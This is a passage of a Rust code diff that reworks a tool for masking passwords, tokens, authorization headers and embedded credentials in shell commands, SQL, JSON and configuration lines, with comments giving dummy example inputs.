+            if matches!(tokens.get(i), Some(Token::End(b'('))) && self.language != Language::Code && w.s.rsplit('=').next().is_some_and(|n| n.eq_ignore_ascii_case("password")) && word(i + 1).is_some_and(|v| quoted(&v)) {
+                around.push((self.now, false));
+                self.now = Command { next: Next::Secret, ..Default::default() };
+                (i, first, before) = (i + 1, false, "");
+                continue;
+            }
+            // "password" : "x"
+            if let Some(a) = after && w.is_one(0) && a.within(0) == 0 && let Some(n) = joins(a.s) && (secret_name(w.s) || is_authorization(w.s)) {
+                i += 1;
+                if a.s.len() == n {
+                    self.now.next = Next::Listed;
                 } else {
-                    out.push_str(q);
-                    out.push_str(&self.argument(inner, !before.starts_with('-') || runs(before)));
-                    out.push_str(q);
-                    at += n;
+                    self.value(&a.part(n, a.s.len()), Next::Listed, false, depth);
                 }
-                (starts, first, whole, before) = (false, false, false, "");
+                (before, first) = ("", false);
                 continue;
             }
-            let mut t = &rest[..token(rest)];
-            if t.is_empty() {
-                // a bracket or a comma
-                starts = matches!(c, '{' | '[' | '<' | '>');
-                whole = false;
-                out.push(c);
-                at += c.len_utf8();
-                continue;
-            }
-            if starts && let Some(i) = self.options.iter().position(|(o, _)| rest.strip_prefix(o).is_some_and(|v| !o.starts_with("--") || v.is_empty() || v.starts_with(['=', ' ']))) {
-                let (o, takes) = self.options.remove(i);
-                let o = if rest[o.len()..].starts_with('=') { &rest[..=o.len()] } else { o };
-                glued = !rest[o.len()..].is_empty() && !rest[o.len()..].starts_with(char::is_whitespace);
-                self.next = match takes {
-                    Takes::Glued if !glued => Next::Plain,
-                    Takes::Glued | Takes::Secret => Next::Secret,
-                    Takes::Login(c) => Next::Login(c),
-                };
-                out.push_str(o);
-                at += o.len();
-                (starts, first, before) = (glued, false, o);
-                continue;
-            }
-            if let Some((from, to)) = userinfo(rest, t) {
-                out.push_str(&rest[..from]);
-                out.push_str("(credentials removed)");
-                at += to;
-                (starts, first, whole) = (false, false, false);
-                continue;
-            }
-            // NAME=value and --name=value, in an address (?a=1&token=x) or a list (user=u,password=x) too
-            if let Some(name) = t.strip_suffix('=') {
-                let v = &rest[t.len()..];
-                out.push_str(t);
-                at += t.len();
-                if starts {
-                    before = t;
-                }
-                if name.is_empty() && self.account {
-                    self.next = Next::Secret; // SET PASSWORD FOR x = 'y'
-                } else if holds_secret(name, v) {
-                    let n = if whole { v.len() } else { reach(v, true, &[',', '&']) };
-                    if !says_nothing(&v[..n]) {
-                        out.push_str(LEFT_OUT);
-                        at += n;
-                        (starts, first, whole) = (false, false, false);
-                    }
-                }
-                // (the value of --name=mysql is no program)
-                starts &= !name.starts_with('-');
-                continue;
-            }
-            if starts {
-                let is = |w: &str| t.eq_ignore_ascii_case(w);
-                if first && !SQL.iter().any(|w| is(w)) {
-                    self.options.clear();
-                }
-                self.program(t);
-                // what is handed to a program that reads a password: echo x | sudo -S id
-                if first && matches!(t, "echo" | "printf") {
-                    let n = reach(rest, false, &[]);
-                    if n > t.len() && rest[n..].trim_start().strip_prefix('|').is_some_and(reads_password) {
-                        out.push_str(&format!("{t} {LEFT_OUT}"));
-                        at += n;
-                        (starts, first, before) = (false, false, "");
-                        continue;
-                    }
-                }
-                let after = rest[t.len()..].trim_start();
-                if is("identified") || (is("user") || is("role")) && ["create", "alter"].iter().any(|w| before.eq_ignore_ascii_case(w)) || is("password") && before.eq_ignore_ascii_case("set") {
-                    self.account = true;
-                } else if is("requirepass") || is("masterauth") || self.account && (is("by") || is("password") && after.starts_with(['\'', '"', '\\'])) {
-                    self.next = Next::Secret;
-                } else if is("password") && after.strip_prefix('(').is_some_and(|v| quoted(v).is_some()) {
-                    // (PASSWORD('x') in SQL)
-                    t = &rest[..rest.len() - after.len() + 1];
-                    self.next = Next::Secret;
-                } else if t.starts_with('-') && (t.starts_with("--") || t.len() > "-pass".len()) && secret_name(t) {
-                    self.next = Next::Secret;
-                } else if plain_name(t) && !t.starts_with('-') && secret_name(t) && after.len() < rest.len() - t.len() && !after.starts_with("==") && let Some(gap) = to_value(after, &["="]) {
-                    // a line of a configuration file: there the value goes on to the end
-                    let v = &after[gap..];
-                    let n = if quoted(v).is_some() { reach(v, true, &[',']) } else { reach(v, false, &[]) };
-                    if !says_nothing(&v[..n]) {
-                        out.push_str(&rest[..rest.len() - v.len()]);
-                        out.push_str(LEFT_OUT);
-                        at += rest.len() - v.len() + n;
-                        (starts, first, before) = (false, false, "");
-                        continue;
-                    }
-                }
-            }
-            if let Some(v) = rest.strip_prefix("pass:").filter(|v| !v.is_empty()) {
-                // openssl's -passin
-                let n = if whole { v.len() } else { reach(v, true, &[]) };
-                if !says_nothing(&v[..n]) {
-                    out.push_str("pass:");
-                    out.push_str(LEFT_OUT);
-                    at += "pass:".len() + n;
-                    (starts, first, whole) = (false, false, false);
+            // password = x y, a line of a configuration file: there the value goes on to the end
+            let name = w.s.trim_start_matches(['$', '@', ':']);
+            if let Some(a) = after && i > tried && !self.doubt && w.within.is_empty() && plain_name(name) && !name.starts_with('-') && a.within(0) == 0 && a.s.starts_with('=') && let Some(n) = joins(a.s) && secret_name(name) {
+                // (the value can be glued to the =)
+                let (at, from) = if a.s.len() > n { (i, n) } else { (i + 1, 0) };
+                // (a list or an object has names of its own)
+                let lists = |v: &Word| v.within(from) == 0 && v.s[from..].starts_with(['{', '[']) && (v.within(from + 1) != 0 || v.s[from + 1..].starts_with(['"', '\'']));
+                let value = word(at).filter(|v| !lists(v));
+                if let Some(v) = value.filter(|v| quoted(&v.part(from, v.s.len()))) {
+                    let (to, rest) = v.value_in_list(from, &|i| v.within(i) == 0);
+                    self.hide(&v, from, to, depth);
+                    self.scan(&v, rest, word(at + 1).is_some(), depth);
+                    (i, before, first) = (at + 1, "", false);
                     continue;
                 }
-            }
-            // a header, or a setting: the name, and the value after it
-            let header = t.get(.."authorization:".len()).filter(|h| h.eq_ignore_ascii_case("authorization:"));
-            let named = header.or(Some(t)).and_then(|t| t.strip_suffix(':')).filter(|n| is_authorization(n) || plain_name(n) && secret_name(n));
-            if let Some(name) = named.filter(|n| rest.len() > n.len() + 1) {
-                t = &rest[..=name.len()];
-                self.next = if is_authorization(name) { Next::Header } else { Next::Secret };
-                if whole {
-                    // all that follows is its value
-                    out.push_str(t);
-                    at += t.len();
-                    let v = &s[at..];
-                    out.push_str(&v[..v.len() - v.trim_start().len()]);
-                    at += v.len() - v.trim_start().len();
-                    (starts, first) = (true, false);
+                let end = at + tokens[at..].iter().take_while(|x| matches!(x, Token::Word(..))).count();
+                if let Some(v) = value && name.len() == w.s.len() && self.language != Language::Code && let Some(last) = word(end - 1) && !matches!(tokens.get(end), Some(Token::Command(_) | Token::End(b'$'))) && !is_empty(&v.s[from..]) && !(at..end).filter_map(word).any(|x| does(x.s)) {
+                    let to = last.inner(if end - 1 == at { from } else { 0 }, last.s.len(), &|i| last.within(i) == 0);
+                    self.cuts.push((v.part(from, v.s.len()).from, last.part(0, to).to, LEFT_OUT));
+                    (i, before, first) = (end, "", false);
                     continue;
                 }
+                tried = end;
             }
-            out.push_str(t);
-            at += t.len();
-            if starts {
-                before = t;
+            let role = std::mem::take(&mut given);
+            if role != Role::Other {
+                self.now.role = role;
             }
-            (starts, first, whole) = (!matches!(self.next, Next::Plain), false, false);
+            self.word(&w, before, args, after, depth);
+            if role != Role::Other {
+                self.now.role = Role::of(base(w.s));
+            }
+            if self.now.role == Role::Sets && !args && base(w.s) == "env" && !starts_program(tokens[i..].iter().map_while(|x| x.word(t)).take(50)) {
+                self.now.role = Role::Prints;
+            }
+            before = w.s;
+            // after a variable comes the program, or another variable: neither is what it announces, but where a list
+            // goes on, as in data={"password": "x"}
+            let name = &w.s[..token(w.s)];
+            if name.ends_with('=') && !args && !name.starts_with('-') && w.within(name.len() - 1) == 0 && plain_name(&name[..name.len() - 1]) {
+                if self.now.next != Next::Listed || !after.is_some_and(|a| a.s.ends_with([',', '}', ']']) && a.within(a.s.len() - 1) == 0) {
+                    self.now.next = Next::Plain;
+                }
+            } else {
+                first = false;
+            }
         }
-        out
     }
 
-    /// The program this word names, if it is one with such options.
+    /// Leave out a word, or a part of one, that was announced as `next`; false when it is something else. `asks`:
+    /// one that starts with a - is an option, and the program asks for the password.
+    fn value(&mut self, w: &Word, next: Next, asks: bool, depth: usize) -> bool {
+        let to = w.s.len();
+        match next {
+            Next::Plain => return false,
+            Next::Secret | Next::Login(_) if asks && w.s.starts_with('-') => return false,
+            // (IDENTIFIED BY PASSWORD 'x')
+            Next::Secret if self.now.account && w.s.eq_ignore_ascii_case("password") => return false,
+            Next::Secret => self.hide(w, 0, to, depth),
+            Next::Login(by) => match w.s.find(by) {
+                Some(i) => self.hide(w, i + by.len_utf8(), to, depth),
+                None => return false,
+            },
+            Next::Header(from) if is_scheme(w.s) => self.now.next = Next::Header(from.or(Some(w.from))),
+            Next::Header(from) => self.hide(&Word { from: from.unwrap_or(w.from), ..*w }, 0, to, depth),
+            Next::Listed if w.within(0) == 0 && w.s.starts_with(['{', '[']) => return false,
+            Next::Listed => {
+                let (end, after) = w.value_in_list(0, &|i| w.within(i) == 0);
+                self.hide(w, 0, end, depth);
+                self.scan(w, after, false, depth);
+            }
+        }
+        true
+    }
+
+    /// Leave out what stands in the word from here to there. Not a command, or what has the answer of one in it, and
+    /// nothing in code that is no string: then the secrets in it are left out.
+    fn hide(&mut self, w: &Word, from: usize, mut to: usize, depth: usize) {
+        to = w.inner(from, to, &|i| w.within(i) == 0);
+        let quote = w.within(from);
+        let starts = quote != 0 && (from == 0 || w.within(from - 1) != quote);
+        // where its first quotes end
+        let one = (from..to).find(|i| w.within(*i) != quote).unwrap_or(to);
+        if self.language == Language::Code {
+            to = one;
+        }
+        if self.doubt {
+            to = split(&w.s[from..to]).map_or(to, |n| from + n);
+        }
+        let v = &w.s[from..to];
+        if is_empty(v) || quote == 0 && v.starts_with(['<', '>']) {
+            return;
+        }
+        if to == w.s.len() && w.open || does(v) || self.language == Language::Code && (!starts || like_code(v)) {
+            return self.nested(&w.part(from, to), "", depth, Next::Plain);
+        }
+        // (ssh and the like split it once more)
+        if self.read_again() && (splits_commands(v) || self.now.role == Role::Prints && v.contains('\\')) {
+            return self.nested(&w.part(from, to), "", depth, Next::Secret);
+        }
+        let part = w.part(from, to);
+        if quote == 0 || starts {
+            self.cuts.push((part.from, part.to, LEFT_OUT));
+        } else {
+            // it starts within quotes that began before it: they are closed as they were
+            self.cuts.push((part.from, w.at[one - 1].1, LEFT_OUT));
+            if one < to {
+                self.cuts.push((w.quotes[quote as usize - 1].1, part.to, ""));
+            }
+        }
+    }
+
+    /// One word. `after`: the next one of the line.
+    fn word(&mut self, w: &Word, before: &str, args: bool, after: Option<Word>, depth: usize) {
+        let is = |x: &str| w.s.eq_ignore_ascii_case(x);
+        if self.now.role == Role::Shell && w.s.starts_with('-') && !w.s.starts_with("--") && w.s.contains('c') {
+            self.now.role = Role::ShellWithC;
+        } else if split(w.s).is_none() {
+            self.program(w.s);
+        }
+        if is("identified") || (is("user") || is("role")) && ["create", "alter"].iter().any(|x| before.eq_ignore_ascii_case(x)) || is("password") && before.eq_ignore_ascii_case("set") {
+            self.now.account = true;
+        } else if is("requirepass") || is("masterauth") || self.now.account && (is("by") || is("password") && after.as_ref().is_some_and(quoted)) {
+            self.now.next = Next::Secret;
+        }
+        self.argument(w, before, args, after.is_some(), depth);
+    }
+
+    /// The secrets in an argument of a program. `before`: the word before it. `more`: another one follows in the line.
+    fn argument(&mut self, w: &Word, before: &str, args: bool, more: bool, depth: usize) {
+        let len = w.s.len();
+        let its = SECRET_OPTIONS.iter().enumerate().find(|(i, (_, o, _))| self.now.options & 1 << i != 0 && w.s.strip_prefix(o).is_some_and(|v| !o.starts_with("--") || v.is_empty() || v.starts_with('=')));
+        if let Some((i, (_, o, takes))) = its {
+            let from = o.len() + usize::from(w.s[o.len()..].starts_with('='));
+            // (another -p can be the port of what sshpass starts; curl takes a login for each address)
+            if !matches!(takes, Takes::Login(_)) {
+                self.now.options &= !(1 << i);
+            }
+            if from == len {
+                self.now.next = match takes {
+                    Takes::Glued => Next::Plain,
+                    Takes::Secret => Next::Secret,
+                    Takes::Login(c) => Next::Login(*c),
+                };
+                return;
+            }
+            match takes {
+                Takes::Login(c) if !w.s[from..].contains(*c) => {}
+                Takes::Login(c) => return self.hide(w, w.s[from..].find(*c).map_or(len, |i| from + i + 1), len, depth),
+                _ => return self.hide(w, from, len, depth),
+            }
+        }
+        // one whose name says so, with the secret as the next word
+        if w.s.starts_with('-') && (w.s.starts_with("--") || len > "-pass".len()) && !w.s.ends_with('=') && token(w.s) == len && secret_name(w.s) {
+            self.now.next = Next::Secret;
+            return;
+        }
+        // (curl -H"X-Api-Key: x")
+        if w.s.starts_with('-') && w.within(0) == 0 && w.within(2) != 0 && w.within(1) == 0 {
+            return self.argument(&w.part(2, len), &w.s[..2], args, more, depth);
+        }
+        // whether a shell or an interpreter gets it
+        let mut run = match self.now.role {
+            _ if self.read_again() => true,
+            Role::SetsWithE if matches!(before, "-e" | "--env" | "-c") => false,
+            _ => before.starts_with('-') && runs(before),
+        };
+        // NAME=value, after --env= too; and from where on that shell or interpreter gets it
+        let (mut p, mut before, option, mut text) = (0, before, before, 0);
+        while let Some(name) = w.s[p..][..token(&w.s[p..])].strip_suffix('=') {
+            if name.contains("://") {
+                break; // (the login in an address comes first)
+            }
+            let v = p + name.len() + 1;
+            if name.is_empty() && self.now.account || holds_secret(name, w, v) {
+                if v == len {
+                    if name.is_empty() {
+                        self.now.next = Next::Secret; // SET PASSWORD FOR x = 'y'
+                    }
+                    return;
+                }
+                // quotes around the value hold it together, unless a shell gets it. Those around the name as well
+                // can hold a command that starts by setting a variable
+                if run && split(&w.s[v..]).is_some() || w.within(v - 1) != 0 && (run || !self.kept(name, before, &w.s[p..], args)) {
+                    return if run { self.nested(&w.part(text, len), option, depth, Next::Plain) } else { self.nested(&w.part(p, len), before, depth, Next::Plain) };
+                }
+                let (to, rest) = if w.within(v - 1) != 0 || name.starts_with('-') || !name.bytes().any(|b| b.is_ascii_lowercase()) { (len, len) } else { w.value_in_list(v, &|i| w.within(i) == 0) };
+                self.hide(w, v, to, depth);
+                return self.scan(w, rest, more, depth);
+            }
+            if runs(name) || p == 0 && name.starts_with('-') {
+                (run, text) = (runs(name), v);
+            }
+            (p, before) = (v, name);
+        }
+        let c = &w.s[p..];
+        // a header, a setting or openssl's pass:x, up to the end of the quotes around it
+        let header = matches!(before, "-H" | "--header" | "--proxy-header");
+        let name = |c: &str| if header { c.find(':').map(|n| n + 1).filter(|n| named(&c[..*n]).is_some()) } else { named(&c[..token(c)]).or(c.starts_with("pass:").then_some("pass:".len())) };
+        if (w.within(p) != 0 || header) && !run && let Some(n) = name(c) && n < c.len() && self.kept(&c[..n - 1], before, c, args) {
+            let v = p + n + c[n..].len() - c[n..].trim_start().len();
+            return self.hide(w, v, len, depth);
+        }
+        if run && split(c).is_some() {
+            self.nested(&w.part(text, len), option, depth, Next::Plain)
+        } else if w.is_one(p) && (split(c).is_some() || self.language(before) == Language::Code) {
+            self.nested(&w.part(p, len), before, depth, Next::Plain)
+        } else {
+            self.scan(w, p, more, depth)
+        }
+    }
+
+    /// Whether an argument in quotes that starts with this name of a secret is its value to the end, and no command
+    /// that begins by setting a variable. `before`: what announced it, an option or another name with a =.
+    fn kept(&self, name: &str, before: &str, all: &str, args: bool) -> bool {
+        // what is known not to be run: a variable for env or a container, a header, an argument by itself
+        let known = self.now.role == Role::Sets || matches!(before, "-H" | "-e" | "-c" | "Environment") || before.starts_with("--") || before.starts_with("-pass") || args && name.starts_with('-');
+        known || (args || before.starts_with('-') || name.starts_with('-')) && plain_name(name) && !splits_commands(all)
+    }
+
+    /// Whether a shell gets to read what the program was given.
+    fn read_again(&self) -> bool {
+        matches!(self.now.role, Role::Runs | Role::Prints | Role::ShellWithC)
+    }
+
+    /// What the program reads in its argument behind this option.
+    fn language(&self, before: &str) -> Language {
+        match self.now.role {
+            Role::Code if before.starts_with('-') && (runs(before) || matches!(before, "-p" | "-R" | "--print" | "--run")) => Language::Code,
+            Role::Sql if matches!(before, "-e" | "--execute") => Language::Sql,
+            _ => Language::Shell,
+        }
+    }
+
+    /// A word whose quotes hold a text of its own: a command for a shell, a statement, JSON.
+    fn nested(&mut self, w: &Word, before: &str, depth: usize, next: Next) {
+        if depth >= DEPTH {
+            return;
+        }
+        let (mut q, was) = (Quoted::default(), self.doubt);
+        let mut t = Text { s: w.s, at: w.at };
+        if self.now.role == Role::Prints && t.s.contains('\\') {
+            q.unescaped(t, 0, t.s.len(), 0, |c| if c == b'\\' { Some("\n") } else { printed(c) });
+            // (printf takes the backslash in front of a quote away, echo doesn't, and who reads it may again)
+            self.doubt = true;
+            t = Text { s: &q.s, at: &q.at };
+        }
+        // (ssh h sh -c 'x': what is in the quotes is still an argument, which one more shell gets)
+        let role = if matches!(self.now.role, Role::Runs | Role::Prints) && before.starts_with('-') && runs(before) { Role::Runs } else { Role::Other };
+        self.text(t, self.language(before), depth + 1, Command { next, role, ..Default::default() });
+        self.doubt = was;
+    }
+
+    /// The secrets within a word, from `p` on: in an address, in a list such as user=u,password=x, in JSON.
+    fn scan(&mut self, w: &Word, mut p: usize, more: bool, depth: usize) {
+        let (from, len, one) = (p, w.s.len(), w.is_one(p));
+        let own = |i: usize| one || w.within(i) == 0;
+        // where that ends which it is in: what stands outside of quotes, the token, and the part of an address,
+        // with the last @ in it
+        let (mut out, mut stop, mut login) = (0, 0, (0, None));
+        while p < len {
+            let mut n = 0;
+            if own(p) {
+                if p >= out {
+                    out = (p..len).find(|i| !own(*i)).unwrap_or(len);
+                }
+                if p >= stop {
+                    stop = p + token(&w.s[p..out]);
+                }
+                n = stop - p;
+                let t = &w.s[p..stop];
+                if n == 0 {
+                    let c = w.s[p..].chars().next().unwrap_or(' ');
+                    if matches!(c, '{' | '[') {
+                        self.now.next = Next::Plain;
+                    }
+                    p += c.len_utf8();
+                    continue;
+                }
+                let colon = t.bytes().any(|b| b == b':');
+                if colon && let Some((a, b)) = userinfo(w.s, p, t, &mut login) {
+                    self.cuts.push((w.at[a].0, w.at[b - 1].1, "(credentials removed)"));
+                    p = b;
+                    continue;
+                }
+                let name = t.strip_suffix('=').filter(|n| holds_secret(n, w, p + t.len()));
+                let field = if colon { named(t) } else { None };
+                let v = p + field.unwrap_or(n);
+                if name.is_some() || field.is_some() && v < len {
+                    if field.is_some_and(|n| is_authorization(&t[..n - 1])) && more && is_scheme(&w.s[v..]) {
+                        self.now.next = Next::Header(Some(w.at[v].0));
+                        return;
+                    }
+                    let (to, rest) = w.value_in_list(v, &own);
+                    self.hide(w, v, to, depth);
+                    p = rest;
+                    continue;
+                }
+                if let Some(n) = field {
+                    if more && w.within(p) == 0 {
+                        self.now.next = if is_authorization(&t[..n - 1]) { Next::Header(None) } else { Next::Secret };
+                    }
+                    return;
+                }
+                // openssl's -passin
+                if t.starts_with("pass:") && p + "pass:".len() < len {
+                    return self.hide(w, p + "pass:".len(), len, depth);
+                }
+                if t.ends_with(['=', ':']) || p + n == len || own(p + n) {
+                    p += n;
+                    continue;
+                }
+            } else {
+                // "name": "value"
+                let q = w.within(p);
+                let e = (p..len).find(|i| w.within(*i) != q).unwrap_or(len);
+                if e < len && own(e) && let Some(n) = joins(&w.s[e..]) && (secret_name(&w.s[p..e]) || is_authorization(&w.s[p..e])) {
+                    let v = e + n;
+                    if v == len {
+                        self.now.next = if more { Next::Listed } else { Next::Plain };
+                        return;
+                    }
+                    if own(v) && matches!(w.s.as_bytes()[v], b'{' | b'[') {
+                        p = v;
+                        continue;
+                    }
+                    let (to, rest) = w.value_in_list(v, &own);
+                    self.hide(w, v, to, depth);
+                    p = rest;
+                    continue;
+                }
+            }
+            // quotes with something glued to them: together they are an argument, or a text of their own
+            let e = (p + n.max(1)..len).find(|i| own(*i) && b",:=?{}[]".contains(&w.s.as_bytes()[*i])).unwrap_or(len);
+            if p == from && e == len {
+                return self.nested(&w.part(p, len), "", depth, Next::Plain);
+            }
+            let part = w.part(p, e);
+            let next = std::mem::take(&mut self.now.next);
+            if !self.value(&part, next, true, depth) {
+                self.word(&part, "", false, None, depth);
+            }
+            p = e;
+        }
+    }
+
+    /// The program this word names, if it is one that matters here.
     fn program(&mut self, w: &str) {
-        let name = w.rsplit('/').next().unwrap_or(w);
+        let name = base(w);
         // (/var/lib/mysql is its data)
         if w != name && ["/var/", "/etc/", "/srv/", "/run/"].iter().any(|d| w.starts_with(d)) {
             return;
         }
-        let its: Vec<(&str, Takes)> = SECRET_OPTIONS.iter().filter(|(p, ..)| p.strip_suffix('*').map_or(name == *p, |p| name.starts_with(p))).map(|(_, o, t)| (*o, *t)).collect();
-        if !its.is_empty() || AFTER_SSHPASS.contains(&name) {
-            self.options = its;
+        let its = SECRET_OPTIONS.iter().enumerate().filter(|(_, (p, ..))| p.strip_suffix('*').map_or(name == *p, |p| name.starts_with(p))).fold(0, |all, (i, _)| all | 1 << i);
+        if its != 0 || AFTER_SSHPASS.contains(&name) {
+            self.now.options = its;
         }
-    }
-
-    /// The word at the start of `s`, which was announced as `next`: how much of `s` it is, and what is shown
-    /// for it. None when it is no secret.
-    fn value(&mut self, s: &str, next: Next, whole: bool) -> Option<(usize, String)> {
-        let word = |s: &str| if whole { s.len() } else { reach(s, true, &[]) };
-        let n = word(s);
-        match next {
-            // IDENTIFIED BY PASSWORD 'x', SET PASSWORD = PASSWORD('x')
-            Next::Secret if self.account && s[..token(s)].eq_ignore_ascii_case("password") => {
-                self.next = Next::Secret;
-                None
+        // (what ssh gets goes to a shell first, whatever that starts)
+        if !self.read_again() {
+            match Role::of(name) {
+                Role::Other if self.now.role == Role::Sets && !w.starts_with('-') && !w.contains('=') => self.now.role = Role::Other,
+                Role::Other => {}
+                r => self.now.role = r,
             }
-            Next::Login(by) => {
-                let login = |w: &str| w.split_once(by).filter(|(_, p)| !p.is_empty()).map(|(u, _)| format!("{u}{by}{LEFT_OUT}"));
-                let shown = match quoted(s).filter(|(q, i)| !whole && i.len() + 2 * q.len() == n) {
-                    Some((q, inner)) => login(inner).map(|l| format!("{q}{l}{q}")),
-                    None => login(&s[..n]),
-                };
-                shown.map(|l| (n, l))
-            }
-            Next::Header => {
-                let scheme = s.split(char::is_whitespace).next().filter(|w| ["bearer", "basic", "digest", "token"].iter().any(|k| w.eq_ignore_ascii_case(k)));
-                let from = scheme.map_or(0, |w| s.len() - s[w.len()..].trim_start().len());
-                if from == s.len() {
-                    self.next = Next::Header;
-                }
-                let n = from + word(&s[from..]);
-                (!says_nothing(&s[from..n])).then(|| (n, LEFT_OUT.into()))
-            }
-            _ => (!says_nothing(&s[..n])).then(|| (n, LEFT_OUT.into())),
         }
     }
 }
 
-/// Whether the word after this one is a command for a shell: sh -c, bash -lc, su --command.
-fn runs(option: &str) -> bool {
-    option.starts_with('-') && !option.starts_with("--") && option.ends_with('c') || option.trim_end_matches('=') == "--command"
+/// Whether a program comes behind the variables that env is given: without one it prints them.
+fn starts_program<'a>(words: impl Iterator<Item = Word<'a>>) -> bool {
+    words.skip_while(|w| !w.s.contains('=')).any(|w| !w.s.contains('='))
 }
 
-/// The quote a text starts with, and what stands between it and the next one like it: 'x', "x", and \"x\" in a
-/// string within a string. None where there is no second one.
-fn quoted(s: &str) -> Option<(&str, &str)> {
-    let q = ["\\\"", "\\'", "\"", "'"].iter().find_map(|q| s.starts_with(q).then(|| &s[..q.len()]))?;
-    let inner = &s[q.len()..];
-    let end = inner.match_indices(q).map(|(i, _)| i).find(|i| !inner[..*i].ends_with('\\'))?;
-    Some((q, &inner[..end]))
+/// Whether the word starts with quotes, or with one that has no second one.
+fn quoted(w: &Word) -> bool {
+    w.within(0) != 0 || w.quotes.iter().any(|q| q.0 == w.from) || w.s.starts_with(['\'', '"', '\\'])
 }
 
-/// How far the word at the start of `s` goes, with what is in quotes: to a space (without `spaces` it is
-/// the whole command), to the end of the command, or to one of `ends`. The quotes and brackets behind it
-/// that close something around it aren't part of it.
-fn reach(s: &str, spaces: bool, ends: &[char]) -> usize {
-    if s.starts_with(LEFT_OUT) {
-        return LEFT_OUT.len();
+/// Whether nothing is left of a value without its quotes and the brackets that open something.
+fn is_empty(value: &str) -> bool {
+    value.trim_matches(['\'', '"', '\\', ' ', '{', '[']).is_empty()
+}
+
+/// [`split`], and not only at blanks: another command can follow.
+fn splits_commands(s: &str) -> bool {
+    s.bytes().any(|b| matches!(b, b'\n' | b';' | b'|' | b'&' | b'(' | b')' | b'<' | b'>' | b'`' | 0xef))
+}
+
+/// How long the name of a header or a setting that holds a secret is, with the : behind it. `t`: a [`token`].
+fn named(t: &str) -> Option<usize> {
+    if let Some(h) = t.get(.."authorization:".len()).filter(|h| h.eq_ignore_ascii_case("authorization:")) {
+        return Some(h.len());
     }
-    let (mut i, mut end) = (0, 0);
-    while let Some(c) = s[i..].chars().next() {
-        let rest = &s[i..];
-        if c == '\\' && i > 0 {
-            i += rest.chars().take(2).map(char::len_utf8).sum::<usize>();
-            end = i;
-        } else if let Some((q, inner)) = quoted(rest) {
-            i += inner.len() + 2 * q.len();
-            end = i;
-        } else if matches!(c, ';' | '|') || rest.starts_with("&&") || c.is_whitespace() && spaces || ends.contains(&c) {
-            break;
-        } else {
-            i += c.len_utf8();
-            if !c.is_whitespace() && !")]}`\"',".contains(c) {
-                end = i;
-            }
+    let name = &t[..t.find(':')?];
+    (name.len() + 1 == t.len() && (is_authorization(name) || plain_name(name) && secret_name(name))).then_some(t.len())
+}
+
+/// Where the command that `tokens[i..]` goes on with ends, if all it prints is a password for the one behind the pipe.
+fn fed(t: Text, tokens: &[Token], i: usize) -> Option<usize> {
+    let words = |from: usize| tokens[from..].iter().map_while(|x| x.word(t));
+    let (mut end, mut quiet) = (i, true);
+    for w in words(i) {
+        let written = (0..w.s.len()).any(|i| matches!(w.s.as_bytes()[i], b'<' | b'>') && w.within(i) == 0);
+        (end, quiet) = (end + 1, quiet && !w.open && !does(w.s) && !written);
+    }
+    let to: Vec<&str> = if end > i && quiet && matches!(tokens.get(end), Some(Token::End(b'|'))) { words(end + 1).map(|w| w.s).collect() } else { return None };
+    reads_password(&to).then_some(end)
+}
+
+/// Whether a command reads a password from the pipe in front of it: chpasswd, passwd --stdin, and what sudo -S
+/// starts, unless that reads on: `echo x | sudo -S sh` runs x where sudo asks for no password.
+fn reads_password(words: &[&str]) -> bool {
+    let is = |w: &&str, names: &[&str]| names.contains(&base(w));
+    let code = takes_code(words) || words.iter().any(|w| is(w, &SHELLS));
+    if !code && words.iter().any(|w| is(w, &["chpasswd"]) || matches!(*w, "--stdin" | "--password-stdin")) {
+        return true;
+    }
+    let Some(mut i) = words.iter().position(|w| is(w, &["sudo"])).map(|i| i + 1) else { return false };
+    // sudo's own options: those that take a value, -s and -i for a shell
+    let valued = STARTERS.iter().find(|(n, _)| *n == "sudo").map_or("", |(_, o)| o);
+    let mut asks = false;
+    while let Some(o) = words.get(i).and_then(|w| w.strip_prefix('-')) {
+        let long = o.starts_with('-');
+        let end = if long { 0 } else { o.find(|c| valued.contains(c)).unwrap_or(o.len()) };
+        if o[..end].contains(['s', 'i']) || matches!(o, "-shell" | "-login") {
+            return false;
         }
+        asks |= o[..end].contains('S') || o == "-stdin";
+        i += 1 + usize::from(!long && end + 1 == o.len());
     }
-    end
+    let its = words.get(i..).unwrap_or_default();
+    let command = its.iter().any(|w| runs(w) && w.ends_with('c') && !w.starts_with("--"));
+    let reads = |(i, w): (usize, &&str)| {
+        let args = || its[i + 1..].iter().filter(|a| !a.starts_with('-') || **a == "-");
+        match base(w) {
+            "xargs" | "tee" | "ssh" | "patch" | "at" | "batch" => true,
+            "su" | "runuser" => !command,
+            "cat" | "crontab" => args().all(|a| *a == "-"),
+            "dd" => !args().take(9).any(|a| a.starts_with("if=")),
+            n if SHELLS.contains(&n) => !command && args().next().is_none(),
+            n if STARTERS.iter().any(|(s, _)| *s == n) => false,
+            _ => takes_code(&its[i..its.len().min(i + 2)]),
+        }
+    };
+    // (of nohup, env and the like it is one of the words behind them)
+    let first = its.iter().position(|w| !w.starts_with('-') && !w.contains('='));
+    let starter = first.is_some_and(|i| STARTERS.iter().any(|(n, _)| *n == base(its[i])));
+    asks && !its.iter().enumerate().skip(first.unwrap_or(0)).take(if starter { its.len() } else { 1 }).any(reads)
 }
 
-/// How long the token at the start of `s` is: to a space, a quote, a bracket, or what separates commands
-/// and the parts of a list or an address; with the = after a name.
-fn token(s: &str) -> usize {
-    let end = s.char_indices().find(|(i, c)| c.is_whitespace() || ";|()`'\"{}[]<>,?&=".contains(*c) || *c == '\\' && s[i + 1..].starts_with(['\'', '"']));
-    end.map_or(s.len(), |(i, c)| if c == '=' { i + 1 } else { i })
-}
-
-/// Where the value starts when one of these marks comes next.
-fn to_value(s: &str, marks: &[&str]) -> Option<usize> {
-    let after = marks.iter().find_map(|m| s.trim_start().strip_prefix(m))?;
-    Some(s.len() - after.trim_start().len())
-}
-
-/// The value after a name in quotes, as in JSON: how long it is, and what is shown for it. None for a list
-/// or an object, which has names of its own.
-fn listed_value(v: &str) -> Option<(usize, &'static str)> {
-    let n = quoted(v).map_or_else(|| reach(v, true, &[',', '&']), |(q, inner)| inner.len() + 2 * q.len());
-    (!v.starts_with(['{', '[']) && !says_nothing(&v[..n])).then_some((n, LEFT_OUT))
-}
-
-/// Whether this is no secret: nothing, or a command whose answer is one, which is worth seeing.
-fn says_nothing(value: &str) -> bool {
-    let v = value.trim_matches(['\'', '"', '\\', ' ']);
-    v.is_empty() || v.starts_with("$(") || v.starts_with('`')
-}
-
-/// Whether the command at the start of `s`, behind a pipe, reads a password from it.
-fn reads_password(s: &str) -> bool {
